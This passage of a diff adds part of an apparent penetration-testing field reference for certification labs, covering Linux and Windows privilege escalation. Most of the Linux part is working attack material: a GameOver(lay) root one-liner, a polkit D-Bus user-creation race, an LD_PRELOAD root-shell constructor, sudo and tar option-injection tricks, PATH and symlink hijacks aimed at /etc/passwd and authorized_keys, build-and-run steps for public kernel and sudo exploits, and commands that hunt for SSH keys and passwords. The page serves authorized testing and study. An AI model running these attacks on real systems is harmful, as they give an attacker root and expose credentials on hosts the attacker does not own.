+run upload_privesc_scripts pspy
+
+# Fallback — Kali: install and locate architecture-specific static binaries
+sudo apt install pspy
+ls -l /usr/share/pspy/
+
+# Transfer pspy64 (or pspy32 after checking the target architecture), then:
+chmod 700 ./pspy64
+./pspy64 -p | tee pspy-processes.log
+
+# Add filesystem events only when investigating a specific recurring action
+./pspy64 -p -f -r /etc -r /opt -r /tmp | tee pspy-deep.log
+
+# If the package is absent, grab the static release (no deps) and transfer it:
+# https://github.com/DominicBreuker/pspy/releases  -&gt; pspy64 / pspy32
+
+# No pspy on the box? Approximate it with shell built-ins (noisier, and it still
+# misses the very shortest-lived jobs pspy catches):
+while :; do for p in /proc/[0-9]*; do tr '\0' ' ' &lt; "$p/cmdline" 2&gt;/dev/null; echo; done; sleep 0.3; done | awk '!seen[$0]++'</code></pre>
+<p class="note">Already staged on this Kali: <code>$TOOLS/pspy64</code> and <code>$TOOLS/pspy32</code> (the <code>pspy</code> package is not installed, so <code>/usr/share/pspy/</code> does not exist here).</p>
+<div class="callout"><strong>What to notice:</strong> root-owned commands, writable scripts or configs, relative child commands, plaintext arguments, predictable temporary files, and the exact recurrence interval. Observe at least one complete timer cycle when practical.</div>
+<div class="callout warn"><strong>Control the noise:</strong> process events are the useful default. Filesystem events can be extremely verbose; enable them for a hypothesis, stop with Ctrl-C, and inspect the saved output locally.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-kernel-triage">Linux Exploit Suggester — offline triage</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># Penelope session (F12): run on the target in memory; output saved on Kali
+run linuxexploitsuggester
+# Confirmed candidate only — upload PoC source, read it, compile on target
+run upload_local_exploits dirtypipe
+
+# Offline alternative (nothing executes on the target)
+# Kali: prepare the database/script before the exam
+git clone --depth 1 https://github.com/The-Z-Labs/linux-exploit-suggester \
+  $TOOLS/linux-exploit-suggester
+
+# Target: collect built-in facts and transfer the small text files to Kali
+uname -a &gt; uname.txt
+cat /etc/os-release &gt; os-release.txt
+
+# Kali: generate candidates without running the script on the target
+$TOOLS/linux-exploit-suggester/linux-exploit-suggester.sh \
+  --uname "$(tr -d '\r\n' &lt; uname.txt)"</code></pre>
+<p class="note">Already staged on this Kali: <code>$TOOLS/linux-exploit-suggester.sh</code> — use that path in place of the cloned folder below.</p>
+<div class="callout warn"><strong>Candidate, not proof:</strong> confirm the distribution build, vendor backports, architecture, kernel configuration, mitigations and every exploit prerequisite. Kernel PoCs can crash the target; use them only after safer privilege paths are exhausted and after reading the source.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-recent-cves">Recent sudo · glibc · OverlayFS · polkit CVEs</summary><div class="operator-card-body">
+<p class="note"><strong>Version first, then the exact build.</strong> Distributions backport fixes without changing the upstream version string, so check the package changelog (<code>apt changelog sudo</code>, <code>rpm -q --changelog sudo</code>) before trusting a range. Download or build every PoC on Kali before the exam and transfer it; the target has no Internet.</p>
+<p class="command-context">Target Linux · bash · low-privilege shell</p>
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled" data-copy-shell="bash"><code># ---- sudo chroot "chwoot" CVE-2025-32463 · sudo 1.9.14 - 1.9.17 (fixed 1.9.17p1) ----
+# Any local user, NO sudoers entry needed: sudo -R loads nsswitch.conf from your fake root
+sudo --version | head -1
+# PoC builds a libnss_ .so with a constructor, then runs: sudo -R woot woot  -&gt; root shell
+# (public PoC script: sudo-chwoot.sh; needs gcc on target, or build the .so on Kali with matching arch)
+
+# ---- Looney Tunables CVE-2023-4911 · glibc 2.34 - 2.38 before the Oct-2023 fix ----
+ldd --version | head -1
+env -i "GLIBC_TUNABLES=glibc.malloc.mxfast=glibc.malloc.mxfast=A" "Z=$(printf '%08192x' 1)" /usr/bin/su --help
+#   Segmentation fault = vulnerable ld.so. PoC brute-forces ASLR against SUID su: can take minutes.
+
+# ---- GameOver(lay) CVE-2023-2640 / CVE-2023-32629 · Ubuntu-packaged kernels only (5.4 &lt;155.172, 5.15, 5.19, 6.2; USN-6250-1) ----
+cat /etc/os-release | grep -i ubuntu; uname -r
+cd "$(mktemp -d)"                     # the one-liner creates l u w m in the current directory
+unshare -rm sh -c "mkdir l u w m &amp;&amp; cp /u*/b*/p*3 l/; setcap cap_setuid+eip l/python3; mount -t overlay overlay -o rw,lowerdir=l,upperdir=u,workdir=w m &amp;&amp; touch m/*;" &amp;&amp; u/python3 -c 'import os;os.setuid(0);os.system("id")'
+#   uid=0 printed? replace "id" with "cp /bin/bash /tmp/rb; chmod +s /tmp/rb" then /tmp/rb -p; delete l u w m after
+
+# ---- polkit D-Bus timing CVE-2021-3560 · polkit 0.113 - 0.118 + accountsservice ----
+# (RHEL/CentOS 8, Ubuntu 20.04, Debian 11 before patch). Creates an admin user by killing
+# dbus-send mid-request; usually needs a few attempts. Public PoC: poc.sh (secnigma).
+pkexec --version     # Debian/Ubuntu say 0.105 with the bug backported: check the changelog
+dpkg -l accountsservice 2&gt;/dev/null | tail -1
+dbus-send --system --dest=org.freedesktop.Accounts --type=method_call --print-reply \
+  /org/freedesktop/Accounts org.freedesktop.Accounts.CreateUser string:hax string:hax int32:1 &amp; sleep 0.005s; kill $!
+id hax   # repeat until the user exists, then set its password the same way via User&lt;UID&gt;.SetPassword</code></pre>
+<div class="callout warn"><strong>Cleanup:</strong> remove created users, SUID copies and overlay directories, and record each in your notes. Looney Tunables and GameOver(lay) touch the loader or kernel; if the first attempt destabilizes the host, a revert costs one of your 24.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-exploit-sources">Where to get each Linux PoC and how to build it</summary><div class="operator-card-body">
+<p class="note">Clone or download on Kali while you still have Internet, build there, then transfer the binary or script to the target (it has none). Prebuilt binaries save time but trust them less: read the source and prefer compiling yourself. Use <code>gcc -static</code> to avoid "GLIBC_2.xx not found" when the target is older than Kali. Keep a dated local copy — repos move or get taken down.</p>
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled" data-copy-shell="bash"><code># CVE-2021-4034  PwnKit (SUID pkexec)
+#   github.com/ly4k/PwnKit         ships prebuilt PwnKit (x64) and PwnKit32, plus source
+#     build:  gcc -shared PwnKit.c -o PwnKit -Wl,-e,entry -fPIC
+#     run:    ./PwnKit            # interactive root shell, or: ./PwnKit 'id'
+#   github.com/berdav/CVE-2021-4034   source only:  make &amp;&amp; ./cve-2021-4034
+
+# CVE-2022-0847  DirtyPipe
+#   github.com/AlexisAhmed/CVE-2022-0847-DirtyPipe-Exploits
+#     build:  bash compile.sh     # = gcc exploit-1.c -o exploit-1 ; gcc exploit-2.c -o exploit-2
+#     run:    ./exploit-2 /usr/bin/sudo   # SUID hijack; attempts restoration — verify original bytes and metadata
+#             ./exploit-1                 # ALT: sets root password to "piped", backs up /tmp/passwd.bak
+#   check first:  github.com/basharkey/CVE-2022-0847-dirty-pipe-checker
+
+# CVE-2021-3156  Sudo Baron Samedit  (sudo &lt; 1.9.5p2)
+#   github.com/blasty/CVE-2021-3156    make ; ./sudo-hax-me-a-sandwich        # lists targets
+#                                      ./sudo-hax-me-a-sandwich &lt;target_number&gt;
+#   github.com/worawit/CVE-2021-3156   python; try exploit_nss.py first; pick by glibc (README)
+
+# CVE-2016-5195  DirtyCow  (old kernels; last resort, can crash the host)
+#   github.com/FireFart/dirtycow   gcc -pthread dirty.c -o dirty -lcrypt
+#     ./dirty &lt;newpass&gt; ; then:  su toor ; and restore:  mv /tmp/passwd.bak /etc/passwd
+
+# CVE-2022-32250 / CVE-2022-2586  nf_tables  (crash-prone, verify the build)
+#   github.com/theori-io/CVE-2022-32250-exploit   apt install libmnl-dev libnftnl-dev    # on Kali
+#     gcc exp.c -o exp -lmnl -lnftnl -w ; ./exp
+#   newer, broader nftables bug:  github.com/Notselwyn/CVE-2024-1086
+#     make ; ./exploit   # kernels 5.14-6.6; prebuilt binary in its release; panics the host afterward
+
+# CVE-2025-32463  sudo chwoot  (sudo 1.9.14-1.9.17)
+#   github.com/pr0v3rbs/CVE-2025-32463_chwoot   self-contained:  bash sudo-chwoot.sh ['id']
+#     the script builds a libnss_ .so with gcc on the host, then runs sudo -R; needs gcc on the target
+#     (to prebuild, compile that .so on Kali for the target architecture)
+
+# CVE-2023-4911  Looney Tunables  (glibc 2.34-2.38)
+#   github.com/leesh3288/CVE-2023-4911 — do NOT run `make` on Kali: its default target
+#   BUILDS AND RUNS ./exp on the build host. Build only, then run on the target:
+#     (Kali) pip install pwntools; python3 gen_libc.py  # patches THIS host's /lib/x86_64-linux-gnu/libc.so.6: copy the TARGET's libc.so.6 to Kali and point ELF() at it first
+#            gcc -o exp exp.c                            # build only, no run
+#     transfer exp + libc.so.6, then on the TARGET: ./exp
+#   The payload is glibc-specific — generate it for the TARGET's glibc (tuned for Ubuntu 22.04 / 2.35)
+
+# CVE-2023-2640 / CVE-2023-32629  GameOver(lay)  (Ubuntu-packaged kernels only, not mainline)
+#   Affected Ubuntu kernels span 5.4 (&lt; 5.4.0-155.172), 5.15, 5.19 and 6.2 lines (USN-6250-1) — not just the 6.2 era
+#   github.com/g1vi/CVE-2023-2640-CVE-2023-32629   no build:  bash exploit.sh   # pure-shell one-liner
+
+# CVE-2021-3560  polkit D-Bus  (polkit 0.113-0.118 + accountsservice)
+#   github.com/secnigma/CVE-2021-3560-Polkit-Privilege-Esclation   no build:  bash poc.sh
+#     run over SSH/nc, not a GUI session; relies on timing, so expect several tries</code></pre>
+<p class="note">On Kali without a specific repo: <code>searchsploit -m &lt;edb-id&gt;</code> copies an Exploit-DB PoC into the current directory, and the <code>exploitdb</code>, <code>peass</code> and <code>seclists</code> packages ship offline. Confirm you may retain these for the assessment. Primary advisories (Qualys, the kernel changelog) state the exact affected builds — a version string alone is not proof. Full offline toolkit catalog (enum, pivot, AD, cracking, build environments): <a href="tool-sources.html">Tool sources &amp; build</a>.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-sudo-abuse-beyond-gtfobins">Sudo abuse beyond GTFOBins</summary><div class="operator-card-body">
+<p class="note">These are alternative primitives, not a batch to run. Match the exact sudoers command, arguments and environment policy. Use a fresh controlled path for any helper; never overwrite an existing file. Remove created SUID helpers and restore any altered mode afterward.</p>
+<pre>
+<button class="copy" type="button">copy</button>
+<code>sudo ssh -o ProxyCommand='cp /bin/bash /tmp/b; chmod 4755 /tmp/b' x ; /tmp/b -p
+sudo systemctl status svc        # only if a pager runs without secure mode; newer systemd often blocks shell escapes
+sudo nginx -c /tmp/evil.conf     # requires an allowed config and the relevant compiled module/permissions
+# Requires sudoers to permit these environment assignments (e.g. SETENV).
+sudo PERL5OPT=-d PERL5DB='system("chmod u+s /bin/bash")' /opt/script.pl
+# Tool-specific: verify that this application actually exposes eval.
+sudo /opt/app-tool eval 'system("bash")'   # bee / wp / drush / artisan</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-sudo-command-hooks">Sudo-allowed programs with command hooks</summary><div class="operator-card-body">
+<details class="recipe-variants" id="consumer-parser-check" data-topic-aliases="7Zip list file GNU tar parser secure pager NetworkManager legacy ifcfg restricted hash oracle"><summary>Installed consumer → parser → privileged effect</summary><div class="variant-body"><div class="table-wrap"><table><caption>Match the installed consumer</caption><thead><tr><th scope="col">Clue</th><th scope="col">Required distinction</th></tr></thead><tbody><tr><td>Archive/list-file input</td><td>GNU tar option parsing, another tool's list-file markers and fixed archive extraction have different argument rules. Inspect the actual vector and parser state.</td></tr><tr><td>Delegated service/script inventory</td><td>Follow installed executable/dependencies and current configuration before stale entries. An absolute wrapper path can still launch a relative child.</td></tr><tr><td>Pager or network configuration</td><td>Verify TTY/secure pager mode or the installed network backend/parser. A modern data file is not necessarily shell-sourced; historical examples retain their prerequisites.</td></tr><tr><td>Imported cache/library/plugin</td><td>Actual runtime/import search and validation, effective parent rights and the named privileged trigger. A writable cache alone is not execution.</td></tr></tbody></table></div><p class="note">Use <a href="script-workflows.html#runtime-contract">one exact runtime/consumer checkpoint</a>. Test the effect under the actual actor; a current-user preflight is not privilege proof. A restricted output/hash oracle can reveal a narrower result than plaintext: compare it with a known-file control and label its output limits. Keep that case as deep reference.</p></div></details>
+
+<p class="note">A binary need not be a shell to cross the boundary. Read its help and manual for hooks, editors, pagers, plugins, configuration includes, and arbitrary file operations—then compare those controls with the exact <code>sudo -l</code> argument rule.</p>
+<pre><button class="copy" type="button">copy</button><code>sudo -l
+/usr/sbin/openvpn --version
+cat &gt; /tmp/openvpn-up.sh &lt;&lt;'EOF'
+#!/bin/sh
+id &gt; /tmp/openvpn-proof
+EOF
+chmod 700 /tmp/openvpn-up.sh
+
+# Example only when sudo permits this OpenVPN invocation and its arguments.
+# --script-security 2 permits user-defined scripts; --up runs a command hook.
+sudo /usr/sbin/openvpn --dev null --ifconfig-noexec --route-noexec \
+  --script-security 2 --up /tmp/openvpn-up.sh
+# Stop after the hook, inspect /tmp/openvpn-proof, then clean up.
+rm -f /tmp/openvpn-up.sh /tmp/openvpn-proof</code></pre>
+<div class="callout warn"><strong>Prerequisite gate:</strong> the exact binary, version, permitted arguments, script policy, and execution identity must all line up. Use a harmless proof before considering a shell, and do not edit an existing configuration. Confirm hook behavior in the <a href="https://openvpn.net/community-docs/community-articles/openvpn-2-6-manual.html">OpenVPN manual</a>.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-tar-wildcard-options">Privileged archive wildcard option injection <a class="tag danger" href="tools.html#remediation">⚠ DESTRUCTIVE</a></summary><div class="operator-card-body">
+<p class="note">This applies only when a privileged job expands an unquoted shell wildcard into arguments for GNU tar from a directory you can write. A writable directory or tar process alone is not enough.</p>
+<pre><button class="copy" type="button">copy</button><code># First capture the exact GNU tar command and its working directory.
+pspy64 -pf -i 1000
+# Vulnerable shape: cd /writable/path &amp;&amp; tar -czf /backup/out.tgz *
+cd /writable/path
+# Stop if any proof filename already exists; never overwrite another file.
+for name in tar-proof.sh tar-proof.result '--checkpoint=1' '--checkpoint-action=exec=sh tar-proof.sh'; do
+  [ ! -e "$name" ] || { echo "Existing file: $name"; exit 1; }
+done
+cat &gt; tar-proof.sh &lt;&lt;'EOF'
+#!/bin/sh
+id &gt; tar-proof.result
+EOF
+chmod 700 tar-proof.sh
+touch -- '--checkpoint=1' '--checkpoint-action=exec=sh tar-proof.sh'
+# After one observed trigger, verify and remove only these newly created files.
+cat tar-proof.result
+rm -f -- '--checkpoint=1' '--checkpoint-action=exec=sh tar-proof.sh' tar-proof.sh tar-proof.result</code></pre>
+<div class="callout"><strong>Why it works:</strong> shell wildcard expansion can place attacker-chosen filenames in tar's argument list, and GNU tar parses option-shaped arguments. A fixed file list, <code>--</code> delimiter, different working directory, non-GNU implementation, or insufficient write access breaks the path. The relevant feature is documented under <a href="https://www.gnu.org/software/tar/manual/html_section/checkpoints.html">GNU tar checkpoints</a>.</div>
+</div></details>
+<p class="note"><strong>Examples that set SUID on <code>/bin/bash</code> change a system file.</strong> Before using the retained Perl/PATH examples, record its owner, group, mode and content hash; restore and verify the original state afterward. Prefer a unique temporary marker to demonstrate command execution when a shell is unnecessary. Removing the helper alone does not undo a SUID change.</p>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-sudo-environment">Sudo environment injection</summary><div class="operator-card-body">
+<p class="note">Use <code>file</code> and <code>readelf -d</code> for static inspection first. <code>ldd</code> may execute code for some binaries/interpreters; restrict it to a trusted installed program. <a href="https://man7.org/linux/man-pages/man1/ldd.1.html">ldd manual</a>.</p>
+<p class="note">This lane exists only when <code>sudo -l</code> shows that the exact allowed command accepts environment assignments through <code>SETENV</code>, <code>env_keep</code>, or an equivalent rule. Sudo normally strips loader variables. The target must also be dynamically linked; secure-execution rules can ignore loader variables for SUID programs.</p>
+<pre><button class="copy" type="button">copy</button><code># Prove every prerequisite before building anything
+sudo -l
+file /exact/allowed-command
+# Only for a trusted installed binary; never use ldd on an untrusted executable:
+ldd /exact/allowed-command
+readelf -d /exact/allowed-command | grep -E 'NEEDED|RPATH|RUNPATH'
+
+# LD_PRELOAD example — only when sudo policy preserves/allows the assignment
+cat &gt; /tmp/preload.c &lt;&lt;'EOF'
+#define _GNU_SOURCE
+#include &lt;stdlib.h&gt;
+#include &lt;unistd.h&gt;
+__attribute__((constructor)) static void init(void) {
+    unsetenv("LD_PRELOAD");
+    setresgid(0,0,0);
+    setresuid(0,0,0);
+    execl("/bin/bash","bash","-p",NULL);
+}
+EOF
+gcc -shared -fPIC -o /tmp/preload.so /tmp/preload.c
+file /tmp/preload.so
+sudo LD_PRELOAD=/tmp/preload.so /exact/allowed-command
+
+# Cleanup after the test
+rm -f /tmp/preload.c /tmp/preload.so</code></pre>
+<div class="callout"><strong>Do not interchange the primitives:</strong> <code>LD_PRELOAD</code> loads a constructor before the program starts. <code>LD_LIBRARY_PATH</code> works only when you identify an exact requested library and supply the symbols the program needs; a random <code>.so</code> will usually just crash it. <code>PYTHONPATH</code>, <code>PERL5OPT</code>, and similar variables matter only when the preserved variable is consumed by the exact allowed runtime. If the target lacks a compiler, build for its architecture and libc in a matching environment.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-trust-something-you-control-patterns">Trust-something-you-control patterns</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code># SUID/root binary calling a helper by name -&gt; PATH injection
+echo -e '#!/bin/bash\nchmod u+s /bin/bash' &gt; /tmp/nvme; chmod +x /tmp/nvme
+PATH=/tmp:$PATH /usr/bin/vulnerable-suid
+
+# root process writes through a path you control -&gt; first verify filename predictability,
+# symlink handling and atomic replacement with a harmless destination
+
+# writable Python import/cache path -&gt; confirm the import path and cache-validation mode
+
+# sudo script filtering paths -&gt; double symlink (TOCTOU)</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-trust-pattern-examples">Trust-pattern examples: import, write and race</summary><div class="operator-card-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Writable Python import path: a root script imports a module from a dir you can write to
+printf 'import os\nos.system("chmod u+s /bin/bash")\n' &gt; "$WRITABLE/$MODULE.py"   # runs when root re-imports $MODULE
+# Root process writes through a path you control: redirect the write onto a sensitive file
+ln -sf /root/.ssh/authorized_keys "$CONTROLLED_OUTPUT"   # the privileged write now lands on your target
+# sudo/root script that checks a path then uses it: swap it between check and use (TOCTOU)
+while :; do ln -sf benign "$F"; ln -sf /etc/passwd "$F"; done &amp;   # win the race on the second access</code></pre>
+<p>Each needs a confirmed privileged consumer: prove the root process actually re-imports the module, writes through the path, or re-reads the file after its check. A writable path alone is not the escalation.</p></div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-credential-hunting">Credential hunting</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code>grep -rEi 'password|passwd|secret' /var/www /opt /etc 2&gt;/dev/null
+cat ~/.bash_history ~/.ssh/id_rsa 2&gt;/dev/null
+find / -name '*.kdbx' -o -name '*.ppk' -o -name 'id_rsa' 2&gt;/dev/null
+find /var/lib/sss/db -name 'cache_*.ldb' -ls 2&gt;/dev/null   # inspect offline with root access and an appropriate parser</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-pgp-gpg-decrypt">PGP / GPG decrypt</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code>gpg --import private.key &amp;&amp; gpg --decrypt secret.pgp
+gpg2john key.asc &gt; h &amp;&amp; john --wordlist=rockyou.txt h   # crack the passphrase</code>
+</pre>
+<p class="note">Any hash or encrypted file you recover: the <a href="field-cracking.html">cracking reference</a> has the hashcat mode, John format and <code>*2john</code> extractor for every format, plus the compiled wordlist.</p>
+</div></details>
+</section><section class="block operational-card-section" data-sec="windows privilege escalation">
+<h2 id="windows-privilege-escalation">Windows privilege escalation</h2>
+<div class="callout"><strong>DLL search-order finding?</strong> Use the <a href="dll-hijack-workflow.html">DLL hijack verification workflow</a> to prove the privileged loader, effective search path, write permission, trigger and restore plan before attempting any lab validation.</div>
+<details class="study-compatibility" data-layout-ui="" data-study-modes="gxcs gxpn osep"><summary>Study relevance: GXCS · GXPN · OSEP</summary><div><ul><li data-study-tag="gxpn"><strong>GXPN N03 · Supporting</strong><br>Related baseline material for endpoint restrictions and escalation; the remaining required depth is: Restricted execution cases with layer-specific failure and restoration evidence. <a href="study-gxpn.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/exploit-researcher-advanced-penetration-tester-gxpn">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li><li data-study-tag="gxcs"><strong>GXCS C03 · Supporting</strong><br>Related baseline material for Windows processes, firewall and PowerShell; the remaining required depth is: Stateful administration, firewall evaluation and structured PowerShell task workflows. <a href="study-gxcs.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/experienced-cyber-security-gxcs">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li><li data-study-tag="osep"><strong>OSEP O08 · Prerequisite</strong><br>Related baseline material for application execution policy; the remaining required depth is: AppLocker rule evaluation and allowed-path versus bypass cases; PowerShell Constrained Language Mode (CLM) prerequisites and limits. <a href="study-osep.html#objective-map">Route status</a> · <a href="https://www.offsec.com/documentation/PEN300-Syllabus.pdf">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li></ul></div></details><p class="chain-link"><a href="output.html#windows-rights">Decode tokens, service SDDL and effective rights</a></p><nav aria-label="Windows privilege-escalation paths" class="state-grid sub-route-map"><a class="state-card" href="#windows-privilege-escalation-first-pass"><b>First pass</b><span>Identity, token, services, tasks, policy and secrets.</span></a><a class="state-card" href="#windows-privilege-escalation-manual-fallback"><b>Manual fallback</b><span>Native enumeration when WinPEAS is unavailable.</span></a><a class="state-card" href="#windows-privilege-escalation-token-privileges"><b>Token rights</b><span>Validate exact privileges before technique selection.</span></a><a class="state-card" href="#windows-privilege-escalation-service-and-installer-abuse"><b>Services &amp; tasks</b><span>Writable configuration and privileged consumers.</span></a><a class="state-card" href="#windows-privilege-escalation-stored-secrets"><b>Stored secrets</b><span>Credentials, registry, files and alternate identities.</span></a><a class="state-card" href="#windows-privilege-escalation-exploit-suggester"><b>Patch triage</b><span>Use patch evidence to bound local exploit candidates.</span></a></nav>
+<div class="callout good"><strong>WinPEAS failed or is blocked?</strong> Use the <a href="#windows-privilege-escalation-manual-fallback">manual fallback</a> with Windows and PowerShell built-ins. Inspect the relationship between privileged services/tasks and controllable files, directories, Registry keys, arguments, DLLs, or credentials.</div>
+<div class="callout"><strong>Need native syntax or a focused primitive?</strong> Open the <a href="references.html#native">native-binary references</a> for LOLBAS, WADComs, and HijackLibs, then verify the token, permission, path, architecture, and trigger locally.</div>
+<details class="block sub operator-card" open=""><summary id="windows-privilege-escalation-first-pass">First pass</summary><div class="operator-card-body">
+<p class="command-context">Windows · PowerShell</p>
+<pre>
+<button class="copy" type="button">copy</button>
+<code>whoami /all
+systeminfo
+Get-CimInstance win32_service | ? {$_.State -eq 'Running'} | select Name,PathName,StartMode
+schtasks /query /fo LIST /v
+cmdkey /list
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+type $env:APPDATA\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt</code>
+</pre>
+<p class="note"><strong>Script delivery:</strong> from the Penelope menu, <code>run upload_privesc_scripts winpeas privesccheck</code> (<a href="penelope.html#pen-windows-enum">Windows modules</a>). If the module stalls in an experimental Windows session, transfer with <a href="transfers.html#nav-kali-windows">Kali → Windows</a>.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-manual-fallback">Manual fallback when WinPEAS fails</summary><div class="operator-card-body">
+<div class="callout"><strong>Fast order:</strong> identity/token → services and tasks → effective ACLs → saved secrets and application configs → local listeners → patch candidates last. Authentication as a user is not the same as an elevated token.</div>
+<div class="callout"><strong>Common misses (each has cost real exam time):</strong>
+<ul>
+<li><strong>No <code>SeImpersonate</code> / <code>SeAssignPrimaryToken</code> in <code>whoami /priv</code> → do NOT burn time on PrintSpoofer/GodPotato.</strong> The "potato" family needs one of those rights. Absent means the path is elsewhere (service, task, registry, saved creds, kernel) — branch on the token first.</li>
+<li><strong>A service running as LocalSystem whose binary OR its folder is writable — or whose path is unquoted — is SYSTEM.</strong> For every SYSTEM service check: writable <code>.exe</code>; writable <em>directory</em> (drop a replacement exe, or a DLL it loads); unquoted path with a writable segment; and whether you can restart it (<code>sc stop NAME &amp; sc start NAME</code>, or a reboot if Start=Auto). A writable service <em>folder</em> is the single most-overlooked Windows win — the scanner flags it; act on it.</li>
+<li><strong>DLL hijacking only helps when the process that loads the DLL runs as SYSTEM.</strong> Replacing a DLL used by a process you launched as your own user (e.g. a Python you started) just re-runs it as you — no elevation.</li>
+<li><strong>Enumerate once, then act.</strong> Re-running WinPEAS / PrivescCheck / PowerUp repeatedly does not change the answer; read the first output top-to-bottom and exploit the first solid finding before trying kernel exploits.</li>
+</ul></div>
+<h3 id="nav-1-identity-token-host-users-and-policy">1 · Identity, token, host, users, and policy</h3>
+<pre><button class="copy" type="button">copy</button><code>whoami /all
+whoami /priv
+whoami /groups
+hostname
+systeminfo
+Get-ChildItem Env:
+net user $env:USERNAME
+net users
+net localgroup
+net localgroup Administrators
+net accounts
+qwinsta
+query user
+
+# PowerShell context
+$PSVersionTable
+[Environment]::Is64BitOperatingSystem
+[Environment]::Is64BitProcess
+Get-LocalUser
+Get-LocalGroup
+Get-LocalGroupMember Administrators</code></pre>
+<div class="callout warn"><strong>Decision:</strong> note integrity level, local/domain identity, group SIDs, UAC context, and enabled privileges. A privilege listed as disabled may still be enableable by the process; a technique still needs the correct Windows build, architecture, service context, and trigger.</div>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-2-services-scheduled-tasks-startup-and-permissions">2 · Services, scheduled tasks, startup, and permissions</summary>
+<div class="details-body"><pre><button class="copy" type="button">copy</button><code># Services: principal, command line, start mode, and state
+Get-CimInstance Win32_Service | Select Name,StartName,State,StartMode,PathName | Format-List
+sc.exe query state= all
+
+# Inspect each promising service and every path component
+sc.exe qc $SERVICE
+sc.exe sdshow $SERVICE
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\$SERVICE" /s
+icacls "C:\Path\service.exe"
+icacls "C:\Path"
+(Get-Acl 'C:\Path\service.exe').Access
+
+# Scheduled and startup consumers
+schtasks /query /fo LIST /v
+Get-ScheduledTask | ForEach-Object { $_; $_.Actions }
+reg query "HKLM\Software\Microsoft\Windows\CurrentVersion\Run"
+reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
+Get-CimInstance Win32_StartupCommand | Select Name,Command,Location,User</code></pre>
+<p class="note">Separate writable service binary, writable service configuration, unquoted-path candidate, missing/searchable DLL, writable task action, and writable task dependency. Each requires a different permission and a reliable restart, schedule, logon, or reboot trigger.</p></div>
+</details>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-3-credentials-deployment-residue-and-application-configuration">3 · Credentials, deployment residue, and application configuration</summary>
+<div class="details-body"><pre><button class="copy" type="button">copy</button><code># Map the layout before grepping: tree /f lists files, /a draws clean ASCII branches
+tree /f /a C:\Users                 # every profile: Desktop, Documents, odd folders
+tree /f /a "C:\Program Files"       # non-default installed apps -&gt; custom-service / DLL leads
+tree /a C:\ &gt; C:\Windows\Temp\tree.txt   # dirs-only skeleton of the whole drive for review</code></pre><pre><button class="copy" type="button">copy</button><code>cmdkey /list
+Get-Content "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" -ErrorAction SilentlyContinue
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s
+reg query "HKCU\Software\Microsoft\Terminal Server Client" /s
+
+Get-ChildItem C:\Windows\Panther -Recurse -File -ErrorAction SilentlyContinue | Where-Object Name -match 'unattend'
+Get-ChildItem C:\Windows\System32\Sysprep -Recurse -Filter *.xml -File -ErrorAction SilentlyContinue
+Get-ChildItem C:\inetpub\wwwroot -Recurse -Filter web.config -File -ErrorAction SilentlyContinue
+
+# Narrow PowerShell content search in likely application locations
+Get-ChildItem C:\inetpub,C:\ProgramData,C:\Users,C:\Backup -Recurse -File -ErrorAction SilentlyContinue |
+  Where-Object {$_.Extension -match '\.(config|ini|xml|txt|ps1|bat|cmd|bak)$'} |
+  Select-String -Pattern 'password|passwd|secret|token|connectionString' -CaseSensitive:$false</code></pre>
+<div class="callout warn"><strong>Control the search:</strong> start with application and deployment directories. A drive-wide recursive search can be slow and noisy; use it only after names, software, and likely paths narrow the hypothesis.</div></div>
+</details>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-4-local-only-services-networking-installer-policy-and-patch-facts">4 · Local-only services, networking, installer policy, and patch facts</summary>
+<div class="details-body"><pre><button class="copy" type="button">copy</button><code>ipconfig /all
+route print
+arp -a
+netstat -ano
+tasklist /svc
+net use
+netsh winhttp show proxy
+
+# Both values must be 1 for AlwaysInstallElevated
+reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+
+# Patch facts generate candidates only; WMIC may be absent on newer Windows
+systeminfo
